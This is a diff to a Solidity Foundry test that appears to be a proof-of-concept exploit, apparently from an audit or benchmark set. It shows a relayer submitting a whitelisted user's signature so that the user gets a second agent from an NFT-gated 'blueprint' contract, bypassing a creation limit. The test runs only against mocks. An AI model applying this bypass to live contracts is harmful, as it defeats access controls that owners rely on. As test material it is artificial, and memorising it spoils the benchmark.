@@ -5,48 +5,71 @@ import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_96_L11_r1 is ExhibitHarness {
-    address internal attacker;
+    uint256 internal constant USER_PK = 0xA11CE;
+    address internal user;
+    address internal relayer;
     MockERC721 internal nft;
+    bytes32 internal projectId2;
+
+    string internal constant PROPOSAL2 = "base64Proposal2";
+    string internal constant SERVER2 = "https://server2";
 
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
 
-        attacker = vm.addr(0xA11CE);
-        _attacker(attacker);
+        _setupFirstAgent();
+        _attackSecondAgentViaSig();
+    }
+
+    function _setupFirstAgent() private {
+        user = vm.addr(USER_PK);
+        relayer = address(0xBEEF);
+
+        _victim(user);
+        _attacker(relayer);
         _protocol(address(blueprint));
 
-        _setupWhitelistedNftOwner();
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        blueprint.addWhitelistAddress(user);
 
-        bytes32 pid1 = keccak256("project-1");
-        vm.prank(attacker);
-        blueprint.createAgentWithNFT(pid1, "proposal-1", address(0), "https://server-1", 1);
+        nft.mint(user, 1);
+        nft.mint(user, 2);
 
-        assertEq(uint256(uint8(blueprint.whitelistUsers(attacker))), 1, "whitelist status changed after first agent");
+        bytes32 projectId1 = keccak256("project1");
 
-        bytes32 pid2 = keccak256("project-2");
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            pid2,
-            "proposal-2",
+        vm.prank(user);
+        blueprint.createAgentWithWhitelistUsers(
+            projectId1,
+            "base64Proposal1",
             address(0),
-            "https://server-2",
+            "https://server1",
+            1
+        );
+    }
+
+    function _attackSecondAgentViaSig() private {
+        projectId2 = keccak256("project2");
+
+        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId2, PROPOSAL2, SERVER2);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(USER_PK, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
+
+        bytes memory data = abi.encodeWithSelector(
+            bytes4(keccak256("createAgentWithSigWithNFT(bytes32,string,address,string,bytes,uint256)")),
+            projectId2,
+            PROPOSAL2,
+            address(0),
+            SERVER2,
+            sig,
             2
         );
 
-        vm.prank(attacker);
-        bool ok = _bypass("whitelistedUserCreatesSecondAgentViaNFT", address(blueprint), data);
+        vm.prank(relayer);
+        bool ok = _bypass("pickupWhitelistUserCreatesSecondAgentViaSig", address(blueprint), data);
         assertTrue(ok, "bypass failed");
 
-        assertEq(uint256(uint8(blueprint.whitelistUsers(attacker))), 1, "whitelist status consumed");
-        assertEq(uint256(uint8(blueprint.nftTokenIdMap(2))), 2, "second NFT not consumed");
-        assertTrue(blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0), "no deployment request");
-    }
-
-    function _setupWhitelistedNftOwner() private {
-        nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        blueprint.addWhitelistAddress(attacker);
-        nft.mint(attacker, 1);
-        nft.mint(attacker, 2);
+        assertEq(blueprint.getLatestUserProjectID(user), projectId2, "second agent not created");
     }
 }
